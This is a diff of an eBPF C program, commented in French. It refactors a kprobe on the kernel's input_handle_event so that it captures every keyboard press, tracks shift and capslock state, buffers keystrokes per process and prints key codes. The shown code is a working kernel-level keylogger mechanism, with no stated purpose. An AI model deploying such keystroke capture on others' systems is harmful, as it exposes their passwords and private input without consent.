@@ -48,13 +48,6 @@ struct {
     __uint(type, BPF_MAP_TYPE_PERF_EVENT_ARRAY);
 } events SEC(".maps");
 
-struct log_event {
-    u32 pid;
-    char msg[MAX_MSG_SIZE];
-};
-
-
-
 // Fonction pour initialiser un tampon circulaire
 void init_buffer(struct msg_buffer *msg_buf) {
     msg_buf->head = 0;
@@ -175,22 +168,7 @@ void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *s
     }
 }
 
-
-
-SEC("kprobe/input_handle_event")
-int wait_for_key_event(struct pt_regs *ctx) {
-    u32 pid = bpf_get_current_pid_tgid() >> 32;
-
-    // Récupération des arguments de input_handle_event
-    unsigned int type = (unsigned int)PT_REGS_PARM2(ctx);
-    unsigned int code = (unsigned int)PT_REGS_PARM3(ctx);
-    int value = (int)PT_REGS_PARM4(ctx);
-
-    // On ne s'intéresse qu'aux pressions de touches clavier (EV_KEY, value == 1)
-    if (type != EV_KEY || value != 1) {
-        return 0;
-    }
-
+static __always_inline int process_keypress(u32 pid, unsigned int code) {
     // Récupérer ou initialiser le buffer
     struct msg_buffer *buf = bpf_map_lookup_elem(&msg_buffers, &pid);
     if (!buf) {
@@ -221,4 +199,28 @@ int wait_for_key_event(struct pt_regs *ctx) {
     }
 
     return 0;
+}
+
+
+SEC("kprobe/input_handle_event")
+int wait_for_key_event(struct pt_regs *ctx) {
+
+    bpf_printk("Key event detected\n");
+    u32 pid = bpf_get_current_pid_tgid() >> 32;
+
+    // Récupération des arguments de input_handle_event
+    unsigned int type = (unsigned int)PT_REGS_PARM2(ctx);
+    unsigned int code = (unsigned int)PT_REGS_PARM3(ctx);
+    int value = (int)PT_REGS_PARM4(ctx);
+
+    // On ne s'intéresse qu'aux pressions de touches clavier (EV_KEY, value == 1)
+    if (type != EV_KEY || value != 1) {
+        return 0;
+    }
+
+    bpf_printk("Key event captured: code=%d\n", code);
+
+
+    // Délégation du traitement à une fonction auxiliaire
+    return process_keypress(pid, code);
 }
